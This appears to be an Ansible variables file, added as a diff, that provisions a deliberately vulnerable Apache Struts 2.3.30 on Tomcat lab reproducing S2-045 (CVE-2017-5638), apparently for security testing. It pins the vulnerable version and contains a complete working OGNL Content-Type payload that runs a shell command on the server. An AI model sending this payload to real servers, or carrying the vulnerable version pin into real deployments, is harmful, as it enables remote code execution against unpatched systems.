@@ -1,0 +1,37 @@
+---
+# Apache Struts version that carries the vulnerability. Vulhub's struts2/s2-045 ships
+# 2.3.30. S2-045 (CVE-2017-5638) affects Struts 2.3.5-2.3.31 and 2.5-2.5.10, so this MUST
+# stay inside that range — 2.3.32 / 2.5.10.1 patched the Jakarta multipart parser. This is
+# the knob that carries the vuln; the role asserts the deployed showcase build matches it.
+struts_version: "2.3.30"
+
+# Apache Tomcat servlet container the showcase WAR is deployed into. 8.5.x is era-appropriate
+# for Struts 2.3.30 and still downloadable from the Apache archive. The flaw is entirely in
+# Struts' multipart parser, so the Tomcat version does not affect exploitability — it only has
+# to be a container the 2.3.30 showcase deploys cleanly on.
+tomcat_version: "8.5.100"
+
+# JDK package. Struts 2.3.x + Tomcat 8.5 target Java 8; that is the fidelity default. If the
+# target distro cannot provide openjdk-8 (e.g. a newer release that dropped it), openjdk-11-jdk
+# is a working fallback for the 2.3.30 showcase — bump this and re-run.
+java_package: "openjdk-8-jdk"
+
+# Where Tomcat is unpacked and the app is served from.
+install_dir: /opt/tomcat
+
+# Directory to download the Tomcat + Struts archives into.
+src_dir: /usr/local/src
+
+# Port the vulnerable servlet container listens on (Vulhub maps container :8080 -> host :8080).
+listen_port: 8080
+
+# Base URLs for the upstream archives (pinned, historical releases live under /archive on both).
+tomcat_src_base: "https://archive.apache.org/dist/tomcat"
+struts_src_base: "https://archive.apache.org/dist/struts"
+
+# The S2-045 exploit payload: a crafted multipart Content-Type header whose value is an OGNL
+# expression. It clears Struts' member-access restrictions, then runs `id` via ProcessBuilder and
+# copies the output into the HTTP response. Sent as the Content-Type header; the success signal is
+# `uid=`. Uses only double quotes internally (safe as a single-quoted YAML scalar) and contains no
+# `{{`/`{%`, so Ansible passes it through verbatim. `#cmd="id"` is the command executed.
+s2045_payload: '%{(#nike="multipart/form-data").(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context["com.opensymphony.xwork2.ActionContext.container"]).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd="id").(#iswin=(@java.lang.System@getProperty("os.name").toLowerCase().contains("win"))).(#cmds=(#iswin?{"cmd.exe","/c",#cmd}:{"/bin/bash","-c",#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}'
